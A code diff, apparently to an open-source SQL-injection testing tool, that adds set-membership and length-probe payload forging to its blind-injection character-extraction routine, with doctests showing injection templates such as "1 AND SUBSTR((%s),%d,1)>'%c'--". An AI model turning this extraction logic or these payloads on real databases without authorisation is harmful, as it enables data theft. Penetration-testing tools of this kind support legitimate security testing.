@@ -129,6 +129,145 @@ def replaceInferenceOperator(payload, replacement):
 
     return re.sub(r"%s(?=%%d|'%%c')" % re.escape(INFERENCE_GREATER_CHAR), lambda match: replacement, payload)
 
+def _charInferenceOperand(payload):
+    """
+    Locates the compared operand around the '%c' character-inference marker, returning
+    (start, end, operand) so a set-membership predicate can be built in its place, or None.
+
+    >>> _charInferenceOperand("1 AND SUBSTR((%s),%d,1)>'%c'--")[2]
+    'SUBSTR((%s),%d,1)'
+    >>> _charInferenceOperand("1 AND '%c'<SUBSTRING((%s),%d,1)--")[2]
+    'SUBSTRING((%s),%d,1)'
+    >>> _charInferenceOperand("1 AND ORD(MID((%s),%d,1))>%d--") is None
+    True
+    """
+
+    marker = "'%s'" % CHAR_INFERENCE_MARK
+    position = payload.find(marker)
+
+    while position != -1:
+        # standard form: <operand> > '<marker>'
+        cursor = position - 1
+        while cursor >= 0 and payload[cursor].isspace():
+            cursor -= 1
+
+        if cursor >= 0 and payload[cursor] == INFERENCE_GREATER_CHAR:
+            cursor -= 1
+            while cursor >= 0 and payload[cursor].isspace():
+                cursor -= 1
+
+            if cursor >= 0 and payload[cursor] == ")":
+                depth, index = 0, cursor
+                while index >= 0:
+                    if payload[index] == ")":
+                        depth += 1
+                    elif payload[index] == "(":
+                        depth -= 1
+                        if depth == 0:
+                            break
+                    index -= 1
+
+                if depth == 0 and index >= 0:
+                    start = index - 1
+                    while start >= 0 and (payload[start].isalnum() or payload[start] in "_.$"):
+                        start -= 1
+                    start += 1
+                    operand = payload[start:cursor + 1]
+
+                    if "%s" in operand and "%d" in operand:
+                        return start, position + len(marker), operand
+
+        # reversed form (e.g. Mckoi): '<marker>' < <operand>
+        cursor = position + len(marker)
+        while cursor < len(payload) and payload[cursor].isspace():
+            cursor += 1
+
+        if cursor < len(payload) and payload[cursor] == "<":
+            cursor += 1
+            while cursor < len(payload) and payload[cursor].isspace():
+                cursor += 1
+
+            start = cursor
+            while cursor < len(payload) and (payload[cursor].isalnum() or payload[cursor] in "_.$"):
+                cursor += 1
+            while cursor < len(payload) and payload[cursor].isspace():
+                cursor += 1
+
+            if cursor < len(payload) and payload[cursor] == "(":
+                depth, index = 0, cursor
+                while index < len(payload):
+                    if payload[index] == "(":
+                        depth += 1
+                    elif payload[index] == ")":
+                        depth -= 1
+                        if depth == 0:
+                            break
+                    index += 1
+
+                if depth == 0 and index < len(payload):
+                    operand = payload[start:index + 1]
+                    if "%s" in operand and "%d" in operand:
+                        return position, index + 1, operand
+
+        position = payload.find(marker, position + len(marker))
+
+    return None
+
+def _charLengthExpression():
+    """
+    Returns the DBMS's length query wrapped around an expression placeholder (e.g. LENGTH((%s))),
+    used to detect the end of a string on character-comparison templates where an empty literal cannot
+    be told apart from a space (e.g. Derby pads shorter strings in comparisons: '' = ' ' is TRUE).
+    """
+
+    root = queries[Backend.getIdentifiedDbms()]
+    query = root.charlength.query if "charlength" in root else root.length.query
+
+    return query.replace("%s", "(%s)")
+
+def _charMembershipPayload(payload, operandInfo, ordinals, expressionUnescaped, idx):
+    """
+    Forges a '%c'-style inference payload asking whether the character at idx is in `ordinals`.
+    Ordinal 0 stands for the end-of-string (and NULL) marker, as in the ordinal (ORD(...)) templates;
+    it is expressed through the expression length instead of an empty string literal because some
+    DBMSes treat '' and ' ' as equal in comparisons (so the latter could never be read otherwise).
+    """
+
+    start, end, operand = operandInfo
+    literals = [unescaper.escape("'%s'" % decodeIntToUnicode(_)) for _ in sorted(ordinals) if _]
+    parts, params = [], []
+    lengthExpr = _charLengthExpression()
+
+    if literals:
+        # guard the literal membership with the length check: on trailing-space-insensitive
+        # comparisons (e.g. Derby, where '' = ' ' is TRUE) a past-the-end empty string would
+        # otherwise match a space member
+        parts.append("(" + lengthExpr + " >= %d AND " + operand + " IN (%s))")
+        params.extend((expressionUnescaped, idx, expressionUnescaped, idx, ",".join(literals)))
+
+    if 0 in ordinals:
+        parts.append("(" + lengthExpr + " < %d)")
+        params.extend((expressionUnescaped, idx))
+        parts.append("(" + operand + " IS NULL)")
+        params.extend((expressionUnescaped, idx))
+
+    predicate = "(" + " OR ".join(parts) + ")"
+    template = payload[:start] + predicate + payload[end:]
+
+    return safeStringFormat(template, tuple(params))
+
+def _charEndPayload(payload, operandInfo, expressionUnescaped, idx):
+    """
+    Forges a '%c'-style inference payload asking whether there is a character at idx (i.e. expression
+    length is at least idx), used as the end-of-string probe in place of the ordinal '>0' comparison.
+    """
+
+    start, end, _ = operandInfo
+    predicate = "(" + _charLengthExpression() + " >= %d)"
+    template = payload[:start] + predicate + payload[end:]
+
+    return safeStringFormat(template, (expressionUnescaped, idx))
+
 def getHuffmanPrior(order, scale, dbms=None):
     """
     Character-level order-N Markov model {context: {ordinal: count}} used to warm the Huffman
@@ -628,6 +767,7 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
 
             return _check()
 
+        charOperand = _charInferenceOperand(payload)
         matchState = {"ptr": None, "length": 0, "position": None}
 
         def matchPredict():
@@ -665,10 +805,16 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
 
         def endProbe(idx):
             """
-            Returns whether there is a character at the given position ('>0' with the classic template)
+            Returns whether there is a character at the given position ('>0' with the classic template,
+            i.e. length >= idx for the '%c' character-comparison templates)
             """
 
-            result = Request.queryPage(safeStringFormat(payload, (expressionUnescaped, idx, 0)), timeBasedCompare=timeBasedCompare, raise404=False)
+            if charOperand is not None:
+                forgedPayload = _charEndPayload(payload, charOperand, expressionUnescaped, idx)
+            else:
+                forgedPayload = safeStringFormat(payload, (expressionUnescaped, idx, 0))
+
+            result = Request.queryPage(forgedPayload, timeBasedCompare=timeBasedCompare, raise404=False)
             incrementCounter(getTechnique())
             return result
 
@@ -759,7 +905,7 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
             def _hasEscape(n):
                 return n[0] == ESCAPE if len(n) == 1 else (_hasEscape(n[0]) or _hasEscape(n[1]))
 
-            template = payload.replace("%s%s" % (INFERENCE_GREATER_CHAR, "%d"), " IN (%s)", 1)
+            template = None if charOperand is not None else payload.replace("%s%s" % (INFERENCE_GREATER_CHAR, "%d"), " IN (%s)", 1)
 
             while len(node) == 2:
                 left, right = node
@@ -773,8 +919,11 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
                     testNode, otherNode = (left, right) if len(leftLeaves) <= len(rightLeaves) else (right, left)
 
                 testSet = _concrete(testNode)
-                setExpr = ','.join(str(_) for _ in testSet)
-                forgedPayload = safeStringFormat(template, (expressionUnescaped, idx, setExpr))
+                if charOperand is not None:
+                    forgedPayload = _charMembershipPayload(payload, charOperand, testSet, expressionUnescaped, idx)
+                else:
+                    setExpr = ','.join(str(_) for _ in testSet)
+                    forgedPayload = safeStringFormat(template, (expressionUnescaped, idx, setExpr))
                 result = Request.queryPage(forgedPayload, timeBasedCompare=timeBasedCompare, raise404=False)
                 incrementCounter(getTechnique())
 
@@ -819,7 +968,10 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
             # If it disagrees, the IN() channel is unreliable here: latch the technique off so the
             # classic '>' bisection takes over for the rest of the run (graceful fallback).
             if not kb.huffmanValidated:
-                verifyPayload = safeStringFormat(replaceInferenceOperator(payload, INFERENCE_EQUALS_CHAR), (expressionUnescaped, idx, value))
+                if charOperand is not None:
+                    verifyPayload = _charMembershipPayload(payload, charOperand, [value], expressionUnescaped, idx)
+                else:
+                    verifyPayload = safeStringFormat(replaceInferenceOperator(payload, INFERENCE_EQUALS_CHAR), (expressionUnescaped, idx, value))
                 verified = Request.queryPage(verifyPayload, timeBasedCompare=timeBasedCompare, raise404=False)
                 incrementCounter(getTechnique())
                 if verified:
@@ -853,8 +1005,7 @@ def bisection(payload, expression, length=None, charsetType=None, firstChar=None
             # (measured to trade accuracy for little/no gain there); time-based relies on plain bisection
             # plus low-cardinality whole-value guessing instead.
             if (not conf.noHuffman and not kb.disableHuffman and (dump or kb.partRun in NAME_PREDICTION_CONTEXTS) and continuousOrder and charsetType is None and not timeBasedCompare
-                    and ("%s%s" % (INFERENCE_GREATER_CHAR, "%d")) in payload
-                    and ("'%s'" % CHAR_INFERENCE_MARK) not in payload):
+                    and (charOperand is not None or (("%s%s" % (INFERENCE_GREATER_CHAR, "%d")) in payload and ("'%s'" % CHAR_INFERENCE_MARK) not in payload))):
                 kb.huffmanProbes = (kb.huffmanProbes or 0) + 1
                 result = huffmanChar(idx)
                 if result is not _HUFFMAN_FALLBACK:
